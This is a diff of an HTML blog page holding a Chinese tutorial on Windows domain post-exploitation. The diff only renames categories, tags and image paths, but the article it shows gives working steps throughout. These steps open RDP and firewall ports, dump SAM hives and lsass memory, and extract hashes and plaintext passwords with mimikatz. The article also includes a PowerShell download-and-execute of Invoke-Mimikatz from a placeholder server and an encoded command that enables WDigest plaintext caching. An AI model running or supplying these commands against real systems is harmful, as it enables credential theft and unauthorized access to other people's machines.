@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,哈希," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -252,20 +252,20 @@
   <div class="article-content">
     <div class="markdown-body">
       <h3 id="一-查看服务器远程端口方法"><a href="#一-查看服务器远程端口方法" class="headerlink" title="一.查看服务器远程端口方法"></a>一.查看服务器远程端口方法</h3><h4 id="通过进程PID查询端口："><a href="#通过进程PID查询端口：" class="headerlink" title="通过进程PID查询端口："></a>通过进程PID查询端口：</h4><p>1.命令 tasklist &#x2F;svc 列出 所有进程信息，找到进程服务名为TermService的进程id。<br>tasklist &#x2F;svc<br>2，得到进程pid 2088 ，再通过查看端口开放信息与管道符过滤 ： netstat -ano | find “进程id名” 找到端口</p>
-<p><img src="/images/notes/057/image-20201125014541000.png" alt="image-20201125014541000"></p>
-<p><img src="/images/notes/057/image-20201125014541001.png" alt="image-20201125014541001"></p>
+<p><img src="/images/notes/055/image-20201125014541000.png" alt="image-20201125014541000"></p>
+<p><img src="/images/notes/055/image-20201125014541001.png" alt="image-20201125014541001"></p>
 <h4 id="通过注册表查询远程服务端口："><a href="#通过注册表查询远程服务端口：" class="headerlink" title="通过注册表查询远程服务端口："></a>通过注册表查询远程服务端口：</h4><p>1.cmd执行 ：reg query “HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp” &#x2F;v “PortNumber”<br>得到十六进制：0xd3d</p>
-<p><img src="/images/notes/057/image-20201125014541002.png" alt="image-20201125014541002"></p>
+<p><img src="/images/notes/055/image-20201125014541002.png" alt="image-20201125014541002"></p>
 <p>2.使用计算机自动转换为十进制，得到3389</p>
-<p><img src="/images/notes/057/image-20201125014541003.jpg" alt="image-20201125014541003"></p>
+<p><img src="/images/notes/055/image-20201125014541003.jpg" alt="image-20201125014541003"></p>
 <h4 id="通过注册表开启远程终端服务3389-命令"><a href="#通过注册表开启远程终端服务3389-命令" class="headerlink" title="通过注册表开启远程终端服务3389 命令"></a>通过注册表开启远程终端服务3389 命令</h4><ol>
 <li>netstat -ano 查看没有开启默认3389端口。</li>
 </ol>
-<p><img src="/images/notes/057/image-20201125014541004.png" alt="image-20201125014541004"></p>
+<p><img src="/images/notes/055/image-20201125014541004.png" alt="image-20201125014541004"></p>
 <p>2.cmd通过注册表开启：REG ADD HKLM\SYSTEM\CurrentControlSet\Control\Terminal” “Server &#x2F;v fDenyTSConnections &#x2F;t REG_DWORD &#x2F;d 00000000 &#x2F;f<br>在开启3389后，在某些情况下，3389防火墙并没有开启允许，<br>允许3389端口通过<br><code>netsh advfirewall firewall add rule name=&quot;Remote Desktop&quot; protocol=TCP dir=in localport=3389 action=allow</code><br>再次查看已开启</p>
-<p><img src="/images/notes/057/image-20201125014541005.png" alt="image-20201125014541005"></p>
+<p><img src="/images/notes/055/image-20201125014541005.png" alt="image-20201125014541005"></p>
 <p>3.关闭远程终端服务3389 命令：REG ADD HKLM\SYSTEM\CurrentControlSet\Control\Terminal” “Server &#x2F;v fDenyTSConnections &#x2F;t REG_DWORD &#x2F;d 11111111 &#x2F;f</p>
-<p><img src="/images/notes/057/image-20201125014541006.png" alt="image-20201125014541006"></p>
+<p><img src="/images/notes/055/image-20201125014541006.png" alt="image-20201125014541006"></p>
 <h3 id="二，获取管理员明文密码"><a href="#二，获取管理员明文密码" class="headerlink" title="二，获取管理员明文密码"></a>二，获取管理员明文密码</h3><h4 id="1-可以直接从内存中读取到明文密码的系统"><a href="#1-可以直接从内存中读取到明文密码的系统" class="headerlink" title="1.可以直接从内存中读取到明文密码的系统"></a>1.可以直接从内存中读取到明文密码的系统</h4><p>windows 2000（5.0），windows xp（5.1），windows2003（5.2），windows7（6.0），windows2008（6.1）<br>读取系统明文注意事项：</p>
 <ol>
 <li>用户登陆过该系统</li>
@@ -276,28 +276,28 @@
 <li>导出第一个文件sam：reg save hklm\sam C:\dump\sam.hiv（导出命令 + 导出路径）</li>
 <li>导出第二个文件sys:reg save hklm\system C:\dump\sys.hiv</li>
 </ol>
-<p><img src="/images/notes/057/image-20201125014541007.png" alt="image-20201125014541007"></p>
+<p><img src="/images/notes/055/image-20201125014541007.png" alt="image-20201125014541007"></p>
 <p>3.使用MImikatz 工具读取hash或者明文 把sam.hiv 文件和sys.hiv文件分别放到与mimikatz同文件夹下：</p>
-<p><img src="/images/notes/057/image-20201125014541008.jpg" alt="image-20201125014541008"></p>
+<p><img src="/images/notes/055/image-20201125014541008.jpg" alt="image-20201125014541008"></p>
 <p>4.运行mimikatz，输入log，输出到log文件<br>再执行命令：lsadump::sam &#x2F;sam:Sam.hiv &#x2F;system:Sys.hiv</p>
-<p><img src="/images/notes/057/image-20201125014541009.png" alt="image-20201125014541009"></p>
+<p><img src="/images/notes/055/image-20201125014541009.png" alt="image-20201125014541009"></p>
 <h4 id="5-再复制-Hash-NTLM-解密，解密站点：www-cmd5-com-，https-www-objectif-securite-ch-ophcrack"><a href="#5-再复制-Hash-NTLM-解密，解密站点：www-cmd5-com-，https-www-objectif-securite-ch-ophcrack" class="headerlink" title="5.再复制 Hash NTLM 解密，解密站点：www.cmd5.com ，https://www.objectif-securite.ch/ophcrack"></a>5.再复制 Hash NTLM 解密，解密站点：<a target="_blank" rel="noopener" href="http://www.cmd5.com/">www.cmd5.com</a> ，<a target="_blank" rel="noopener" href="https://www.objectif-securite.ch/ophcrack">https://www.objectif-securite.ch/ophcrack</a></h4><h4 id="procdump-工具获取内存文件"><a href="#procdump-工具获取内存文件" class="headerlink" title="procdump 工具获取内存文件"></a>procdump 工具获取内存文件</h4><p>上传procdump到目标系统。</p>
-<h4 id="1-导出lsass-dmp-执行命令：-procdumpx64-exe-accepteula-ma-lsass-exe-lsass-dmp"><a href="#1-导出lsass-dmp-执行命令：-procdumpx64-exe-accepteula-ma-lsass-exe-lsass-dmp" class="headerlink" title="1.导出lsass.dmp ,执行命令： procdumpx64.exe -accepteula -ma lsass.exe lsass.dmp"></a>1.导出lsass.dmp ,执行命令： procdumpx64.exe -accepteula -ma lsass.exe lsass.dmp</h4><p><img src="/images/notes/057/image-20201125014541010.png" alt="image-20201125014541010"></p>
+<h4 id="1-导出lsass-dmp-执行命令：-procdumpx64-exe-accepteula-ma-lsass-exe-lsass-dmp"><a href="#1-导出lsass-dmp-执行命令：-procdumpx64-exe-accepteula-ma-lsass-exe-lsass-dmp" class="headerlink" title="1.导出lsass.dmp ,执行命令： procdumpx64.exe -accepteula -ma lsass.exe lsass.dmp"></a>1.导出lsass.dmp ,执行命令： procdumpx64.exe -accepteula -ma lsass.exe lsass.dmp</h4><p><img src="/images/notes/055/image-20201125014541010.png" alt="image-20201125014541010"></p>
 <p>2.把lsass.dmp 放到同mimikatz文件夹内再使用MImikatz 工具读取lsass.dmp：<br>先保存到log再执行：<br>sekurlsa::minidump lsass.dmp<br>sekurlsa::logonPasswords full<br>3.查看mimikatz_log 可得到Hash NTLM</p>
-<p><img src="/images/notes/057/image-20201125014541011.png" alt="image-20201125014541011"></p>
-<p><img src="/images/notes/057/image-20201125014541012.png" alt="image-20201125014541012"></p>
+<p><img src="/images/notes/055/image-20201125014541011.png" alt="image-20201125014541011"></p>
+<p><img src="/images/notes/055/image-20201125014541012.png" alt="image-20201125014541012"></p>
 <h4 id="任务管理器导出内存hash文件"><a href="#任务管理器导出内存hash文件" class="headerlink" title="任务管理器导出内存hash文件"></a>任务管理器导出内存hash文件</h4><p>1.打开在任务管理器，在详细信息那一项，找到lsass.exe进程，右键选择创建存储文件</p>
-<p><img src="/images/notes/057/image-20201125014541013.jpg" alt="image-20201125014541013"></p>
+<p><img src="/images/notes/055/image-20201125014541013.jpg" alt="image-20201125014541013"></p>
 <p>2.把lsass.dmp 放到同mimikatz文件夹内再使用MImikatz 工具读取lsass.dmp：sekurlsa::minidump lsass.dmp<br>sekurlsa::logonPasswords full</p>
-<p><img src="/images/notes/057/image-20201125014541014.png" alt="image-20201125014541014"></p>
+<p><img src="/images/notes/055/image-20201125014541014.png" alt="image-20201125014541014"></p>
 <h4 id="Powershell-Mimikatz-内存读取"><a href="#Powershell-Mimikatz-内存读取" class="headerlink" title="Powershell + Mimikatz 内存读取"></a>Powershell + Mimikatz 内存读取</h4><p>1.powershell “IEX (New-Object Net.WebClient).DownloadString(‘服务器地址&#x2F;Invoke-Mimikatz.ps1’); Invoke-Mimikatz”</p>
 <h4 id="Mimikatz-直接读取hash或者明文"><a href="#Mimikatz-直接读取hash或者明文" class="headerlink" title="Mimikatz 直接读取hash或者明文"></a>Mimikatz 直接读取hash或者明文</h4><p>1.上传mimikatz到目标系统运行保存到文件：log<br>2.执行命令: privilege::debug<br>3.执行命令：sekurlsa::logonpasswords</p>
-<p><img src="/images/notes/057/image-20201125014541015.png" alt="image-20201125014541015"></p>
+<p><img src="/images/notes/055/image-20201125014541015.png" alt="image-20201125014541015"></p>
 <h4 id="修改注册表，让重启管理员重新输入密码，读取密码明文（6-1以上版本）"><a href="#修改注册表，让重启管理员重新输入密码，读取密码明文（6-1以上版本）" class="headerlink" title="修改注册表，让重启管理员重新输入密码，读取密码明文（6.1以上版本）"></a>修改注册表，让重启管理员重新输入密码，读取密码明文（6.1以上版本）</h4><p>1.修改注册表命令<br>Powershell -ENC dAByAHkAIAB7ACAATgBlAHcALQBJAHQAZQBtAFAAcgBvAHAAZQByAHQAeQAgAC0AUABhAHQAaAAgAEgASwBMAE0AOgBcAFMAWQBTAFQARQBNAFwAQwB1AHIAcgBlAG4AdABDAG8AbgB0AHIAbwBsAFMAZQB0AFwAQwBvAG4AdAByAG8AbABcAFMAZQBjAHUAcgBpAHQAeQBQAHIAbwB2AGkAZABlAHIAcwBcAFcARABpAGcAZQBzAHQAIAAtAE4AYQBtAGUAIABVAHMAZQBMAG8AZwBvAG4AQwByAGUAZABlAG4AdABpAGEAbAAgAC0AVAB5AHAAZQAgAEQAVwBPAFIARAAgAC0AVgBhAGwAdQBlACAAMQAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwB0AG8AcAAgAH0AYwBhAHQAYwBoACAAewAgAH0A<br>打开cmd 复制执行：</p>
-<p><img src="/images/notes/057/image-20201125014541016.png" alt="image-20201125014541016"></p>
+<p><img src="/images/notes/055/image-20201125014541016.png" alt="image-20201125014541016"></p>
 <p>2.重启或者注销后重新登陆输入密码，可以直接读取到登陆用户的明文密码<br>注销之后再次使用mimikatz读取<br>查看mimikatz_log,得到明文Sqldumper.exe dump lsass内存在安装有sql server 数据库的主机上，可以利用sql server自带的工具进行dump lsass内存版本：SQL Server 2019、SQL Server 2017、SQL Server 2016、SQL Server 2014、SQL Server 2012、SQL Server 2008、SQL Server 2005微软资料：<a target="_blank" rel="noopener" href="https://docs.microsoft.com/zh-CN/troubleshoot/sql/tools/use-sqldumper-generate-dump-file%E8%B7%AF%E5%BE%84">https://docs.microsoft.com/zh-CN/troubleshoot/sql/tools/use-sqldumper-generate-dump-file路径</a></p>
-<p><img src="/images/notes/057/image-20201125014541017.png" alt="image-20201125014541017"></p>
-<p><img src="/images/notes/057/image-20201125014541018.png" alt="image-20201125014541018"></p>
+<p><img src="/images/notes/055/image-20201125014541017.png" alt="image-20201125014541017"></p>
+<p><img src="/images/notes/055/image-20201125014541018.png" alt="image-20201125014541018"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">例如sql server 2008 </span><br><span class="line">C:\Program Files\Microsoft SQL Server\100\Shared</span><br><span class="line"></span><br><span class="line">版本对应的文件夹</span><br><span class="line">    150 for SQL Server 2019</span><br><span class="line">    140 for SQL Server 2017</span><br><span class="line">    130 for SQL Server 2016</span><br><span class="line">    120 for SQL Server 2014</span><br><span class="line">    110 for SQL Server 2012</span><br><span class="line">    2008 年 100 SQL Server 100</span><br><span class="line">    90 for SQL Server 2005</span><br><span class="line"></span><br><span class="line">dump 命令:</span><br><span class="line">Sqldumper.exe [lsass进程id] 0 0x01100</span><br><span class="line"></span><br><span class="line">会在同Sqldumper.exe 目录下生成dmpm文件</span><br><span class="line"></span><br><span class="line">sekurlsa::minidump 生成的文件.dmpm</span><br><span class="line">sekurlsa::logonPasswords full</span><br></pre></td></tr></table></figure>
 
 <h4 id="利用系统自带dll内置的函数-dump-lsass进程内存"><a href="#利用系统自带dll内置的函数-dump-lsass进程内存" class="headerlink" title="利用系统自带dll内置的函数 dump lsass进程内存"></a>利用系统自带dll内置的函数 dump lsass进程内存</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">#好处可以再命令行进行操作并且不需要上传另外的文件，系统自带dll dump</span><br><span class="line">进程id：500</span><br><span class="line">powershell -c &quot;rundll32 C:\windows\system32\comsvcs.dll, MiniDump 500 C:\lsass.dmp full&quot;</span><br></pre></td></tr></table></figure>
@@ -345,12 +345,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%93%88%E5%B8%8C/">
-              #哈希
             </a>
           </span>
           
